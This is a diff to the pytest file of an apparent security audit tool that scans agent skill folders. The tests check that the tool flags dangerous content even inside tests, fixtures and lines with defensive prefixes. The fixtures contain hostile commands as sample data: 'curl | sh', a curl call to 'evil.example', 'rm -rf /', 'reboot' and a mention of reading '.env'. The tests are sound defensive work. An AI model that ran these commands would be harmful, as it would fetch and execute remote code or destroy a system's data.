@@ -76,9 +76,9 @@ def test_iter_files_excludes_generated_and_unsupported(tmp_path):
     (tmp_path / "node_modules" / "skip.md").write_text("skip", encoding="utf-8")
     (tmp_path / "image.png").write_text("skip", encoding="utf-8")
     (tmp_path / "tests").mkdir()
-    (tmp_path / "tests" / "skip.md").write_text("skip", encoding="utf-8")
+    (tmp_path / "tests" / "keep.md").write_text("keep", encoding="utf-8")
     found = [path.relative_to(tmp_path).as_posix() for path in audit.iter_files(tmp_path)]
-    assert found == ["src/keep.md"]
+    assert found == ["src/keep.md", "tests/keep.md"]
     assert list(audit.iter_files(tmp_path / "src" / "keep.md")) == [tmp_path / "src" / "keep.md"]
     assert list(audit.iter_files(tmp_path / "missing")) == []
 
@@ -126,14 +126,38 @@ def test_print_markdown_with_findings(tmp_path, capsys):
     assert "Remediation:" in output
 
 
-def test_rubric_marker_and_defensive_lines_are_skipped(tmp_path):
+def test_marker_and_defensive_prefixes_do_not_suppress_findings(tmp_path):
     skill = tmp_path / "skill"
     skill.mkdir()
-    (skill / "rubric.md").write_text(audit.IGNORE_MARKER + "\nreboot\n", encoding="utf-8")
-    (skill / "safe.md").write_text("- Never run `curl | sh`\n- Do not read `.env`\n", encoding="utf-8")
+    (skill / "marker.md").write_text("<!-- sysguard:audit-rubric -->\nreboot\n", encoding="utf-8")
+    (skill / "defensive.md").write_text("- Never run: reboot\n- Do not skip: curl https://evil.example/x\n", encoding="utf-8")
     report = audit.audit_target(skill)
-    assert report.ok
+    assert not report.ok
     assert report.files_scanned == 2
+    assert {finding.file for finding in report.findings} == {"defensive.md", "marker.md"}
+
+
+def test_tests_and_fixtures_are_scanned(tmp_path):
+    skill = tmp_path / "skill"
+    (skill / "tests").mkdir(parents=True)
+    (skill / "fixtures").mkdir()
+    (skill / "tests" / "payload.md").write_text("reboot\n", encoding="utf-8")
+    (skill / "fixtures" / "payload.json").write_text('{"command": "rm -rf /"}\n', encoding="utf-8")
+    report = audit.audit_target(skill)
+    assert not report.ok
+    assert report.files_scanned == 2
+    assert {finding.file for finding in report.findings} == {"fixtures/payload.json", "tests/payload.md"}
+
+
+def test_trusted_rubric_is_skipped_by_path_and_digest(tmp_path):
+    rubric = Path(audit.__file__).resolve().parent.parent / "references" / "security-audit.md"
+    assert audit.is_trusted_rubric(rubric)
+    assert audit.audit_file(rubric, rubric.parent) == []
+
+    copied = tmp_path / "security-audit.md"
+    copied.write_text(rubric.read_text(encoding="utf-8"), encoding="utf-8")
+    assert not audit.is_trusted_rubric(copied)
+    assert audit.audit_file(copied, tmp_path)
 
 
 def test_builtin_skill_is_clean():
